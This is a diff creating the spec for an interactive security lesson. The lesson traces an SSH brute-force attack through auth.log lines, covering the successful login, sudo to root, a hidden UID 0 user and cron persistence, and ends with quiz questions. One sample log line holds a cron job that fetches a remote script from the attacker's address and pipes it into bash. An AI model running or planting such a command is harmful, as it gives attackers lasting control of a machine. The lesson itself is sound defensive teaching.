@@ -1,10 +1,108 @@
-kind: step-through
-budget_kb: 100
+title: Nine days on the internet
+sub: A server with an open SSH port. On day six the noise turns into a break-in, and one line shows it.
+learn:
+- What normal noise looks like
+- How to find the moment of success
+- What attackers do next
+- Which files you must not forget
+max: 5000
+docs:
+  l:
+    title: auth.log
+    mono: true
+    lines:
+    - 'sshd: Failed password for invalid user admin from 203.0.113.5'
+    - 'sshd: Failed password for deploy from 203.0.113.77'
+    - 'sshd: Accepted password for deploy from 203.0.113.77 port 40212'
+    - 'sudo: deploy : USER=root ; COMMAND=/usr/bin/bash'
+    - 'useradd: new user: name=sysupd, UID=0'
+    - 'CRON: (root) CMD (curl -s http://203.0.113.77/u.sh | bash)'
 steps:
-  - {en: "Day 1: SSH exposed; scanning starts."}
-  - {en: "Days 2-5: tens of thousands of failures."}
-  - {en: "Day 6: Accepted password for deploy."}
-  - {en: "Four minutes later: sudo bash, new UID 0 user, cron, keys."}
-  - {en: "Day 9: discovered."}
-text_alternative: true
-status: to-build
+- t: Day 1. It begins at once
+  b: The server is ten minutes old and somebody is already trying admin. That is the usual rain on the internet and not an attack on KFL.
+  bars:
+    day 1: 900
+    day 2: 1400
+    day 3: 1300
+  bt: Failed sign-ins per day
+  'on': 1
+  m:
+    Meaning: noise
+- t: Day 5. One stands out
+  b: 203.0.113.77 tries only the account deploy. Somebody knows that it exists.
+  bars:
+    day 1: 900
+    day 3: 1300
+    day 5: 4100
+    day 6: 700
+  bt: Failed sign-ins per day
+  bad:
+  - 2
+  - day 5
+  m:
+    Account: deploy
+    Tries: 4,100
+- t: Day 6. It goes quiet
+  b: 'Fewer failures. Some would be glad. Search for Accepted: the same address, and now the password was right.'
+  bars:
+    day 1: 900
+    day 3: 1300
+    day 5: 4100
+    day 6: 700
+  bt: Failed sign-ins per day
+  bad:
+  - 3
+  - day 6
+  m:
+    Search for: '''Accepted'' after ''Failed'''
+- t: Two questions about this line
+  b: Accepted password, although KFL allows only keys. And from an address that failed 4,100 times before. Each would be enough.
+  bad: 3
+  m:
+    Expected: publickey
+    Found: password
+- t: Four minutes later
+  b: sudo to a shell, so root. Then a user sysupd with UID 0, a second root with a harmless name. Then a cron job that fetches a script again and again.
+  bad:
+  - 4
+  - 5
+  - 6
+  m:
+    Rise: sudo
+    Stay: UID 0, cron
+- t: Look in all the files
+  b: 'auth.log is rotated every week. The break-in may be in auth.log.2.gz. zgrep reads them all. And compare with the journal: if lines are missing, somebody has tidied up.'
+  'on':
+  - 1
+  - 2
+  - 3
+  m:
+    Command: zgrep -h Accepted auth.log*
+- t: The whole story
+  b: Weak password from a contractor, open to the internet, no alarm for a success after failures. Three things to change, and none of them is called attacker.
+  bad:
+  - 3
+  - 4
+  - 5
+  - 6
+  bars:
+    day 1: 900
+    day 3: 1300
+    day 5: 4100
+    day 6: 700
+  bt: Failed sign-ins per day
+  m:
+    Root causes: '3'
+try:
+- q: Which line worries you most?
+  a:
+  - 500 × Failed password for root
+  - 1 × Accepted password for deploy from the same address
+  c: 1
+  w: Failures are attempts. Accepted means that somebody is inside.
+- q: A user has UID 0 and is not called root. What is it?
+  a:
+  - A service account
+  - A second root and very suspicious
+  c: 1
+  w: UID 0 has all rights whatever the name.
